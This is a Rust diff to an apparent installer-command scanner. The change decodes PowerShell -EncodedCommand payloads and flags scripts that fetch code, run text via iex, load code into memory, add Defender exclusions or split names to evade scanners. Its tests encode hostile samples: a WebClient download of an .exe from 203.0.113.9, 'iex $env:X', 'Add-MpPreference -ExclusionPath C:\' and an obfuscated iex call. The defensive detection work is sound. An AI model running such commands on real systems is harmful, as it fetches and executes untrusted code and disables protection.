@@ -383,7 +383,7 @@ pub(crate) fn installer_command(line: &str) -> Vec<Finding> {
     });
     let encoded = calls(&["powershell", "pwsh"]) && words.windows(2).any(|w| {
         let flag = w[0].to_ascii_lowercase();
-        matches!(flag.as_str(), "-e" | "-ec" | "-enc" | "-encodedcommand" | "/enc" | "/e") && base64_of_utf16(w[1])
+        matches!(flag.as_str(), "-e" | "-ec" | "-enc" | "-encodedcommand" | "/enc" | "/e") && decode_command(w[1]).is_some_and(|script| hidden_script(&script))
     });
     let web = has_web_address(&l) && !only_official_sites(&l);
     let fetches = web && strong_download_sign(&l)
@@ -402,15 +402,29 @@ pub(crate) fn installer_command(line: &str) -> Vec<Finding> {
     )]
 }
 
-/// Base64 of UTF-16 text, which is what PowerShell's `-EncodedCommand` takes: every other byte of
-/// a command is zero, but for the words of a comment in another script. Of other data, one in 256 is.
-fn base64_of_utf16(w: &str) -> bool {
+/// The script behind PowerShell's `-EncodedCommand`: base64 of UTF-16 text. `None` for a word that is
+/// something else: every other byte of a script is zero, of other data one in 256 is.
+fn decode_command(w: &str) -> Option<String> {
     let value = |c: u8| b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/".iter().position(|&x| x == c).map(|p| p as u32);
-    let sixes: Option<Vec<u32>> = w.trim_end_matches('=').bytes().take(400).map(value).collect();
-    let Some(sixes) = sixes.filter(|s| s.len() >= 16) else { return false };
-    let bytes: Vec<u8> = sixes.as_chunks::<4>().0.iter().flat_map(|c| ((c[0] << 18 | c[1] << 12 | c[2] << 6 | c[3]).to_be_bytes()[1..]).to_vec()).collect();
-    let zeros = bytes.iter().skip(1).step_by(2).filter(|&&b| b == 0).count();
-    zeros * 10 >= bytes.len() / 2 * 3
+    let mut sixes = w.trim_end_matches('=').bytes().map(value).collect::<Option<Vec<u32>>>().filter(|s| s.len() >= 16)?;
+    sixes.resize(sixes.len().next_multiple_of(4), 0);
+    let bytes: Vec<u8> = sixes.as_chunks::<4>().0.iter().flat_map(|c| (c[0] << 18 | c[1] << 12 | c[2] << 6 | c[3]).to_be_bytes().into_iter().skip(1)).collect();
+    let units: Vec<u16> = bytes.as_chunks::<2>().0.iter().map(|c| u16::from_le_bytes(*c)).collect();
+    let plain = units.iter().filter(|&&u| u < 256).count();
+    (plain * 10 >= units.len() * 3).then(|| String::from_utf16_lossy(&units))
+}
+
+/// Whether a decoded script is hidden for a reason. Installers encode ordinary clean-up scripts only
+/// to get them through the command line in one piece; this asks for what nobody does in the open:
+/// fetching, running text, loading code into memory, silencing Defender, or hiding once more.
+fn hidden_script(script: &str) -> bool {
+    let s = script.to_lowercase();
+    let words = ["invoke-expression", "frombase64string", "-encodedcommand", "reflection.assembly", "assembly]::load", "add-mppreference", "set-mppreference", "tcpclient", "virtualalloc", "getdelegateforfunctionpointer", "[char]", "mshta"];
+    let runs_text = s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| w == "iex");
+    // Names cut in pieces so that no scanner reads them: 'i'+'ex', i`e`x.
+    let cut = s.matches("'+'").count() >= 3 || s.matches('`').count() >= 10;
+    let fetches = (DOWNLOADS.iter().any(|k| s.contains(k)) || s.contains("irm ")) && !(has_web_address(&s) && only_official_sites(&s));
+    runs_text || cut || fetches || words.iter().any(|w| s.contains(w))
 }
 
 /// `-enc` and its short forms followed by base64.
@@ -788,6 +802,21 @@ pub(crate) mod tests {
             "cmd.exe /c curl -o a.exe --url=http://203.0.113.9/a.exe",
         ] {
             assert_eq!(rules(installer_command(bad)), ["builtin.installer_fetches_code"], "{bad}");
+        }
+        // Encoded commands are judged by what they say (MobaXterm's installer cleans up after itself so).
+        let encode = |script: &str| {
+            let b: Vec<u8> = script.encode_utf16().flat_map(u16::to_le_bytes).collect();
+            let digits = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+            let text: String = b.chunks(3).flat_map(|c| {
+                let v = u32::from(c[0]) << 16 | u32::from(*c.get(1).unwrap_or(&0)) << 8 | u32::from(*c.get(2).unwrap_or(&0));
+                (0..4).map(move |i| if i <= c.len() { digits[(v >> (18 - 6 * i) & 63) as usize] as char } else { '=' })
+            }).collect();
+            format!("\"C:\\Windows\\System32\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -EncodedCommand {text}")
+        };
+        let cleanup = "$ErrorActionPreference = 'Stop'\nfunction Log($msg) { Write-Output ('cleanup: ' + $msg) }\n$d = [Environment]::GetFolderPath('CommonApplicationData')\nif (Test-Path $d) { Remove-Item (Join-Path $d 'App') -Recurse }";
+        assert!(installer_command(&encode(cleanup)).is_empty());
+        for bad in ["$c = New-Object Net.WebClient; $c.DownloadFile('http://203.0.113.9/a.exe', 'a.exe')", "# dọn dẹp thư mục tạm\niex $env:X", "Add-MpPreference -ExclusionPath C:\\", "&('i'+'e'+'x'+'') $a"] {
+            assert_eq!(rules(installer_command(&encode(bad))), ["builtin.installer_fetches_code"], "{bad}");
         }
         for ok in ["MobaXterm.exe -e http://curl.example/page \"curl support\" cmd /c start", "powershell.exe -e C:\\ProgramFilesAppSetup", "msiexec /i a.msi HOMEPAGE=http://a.example/x.exe curl "] {
             assert!(installer_command(ok).is_empty(), "{ok}");
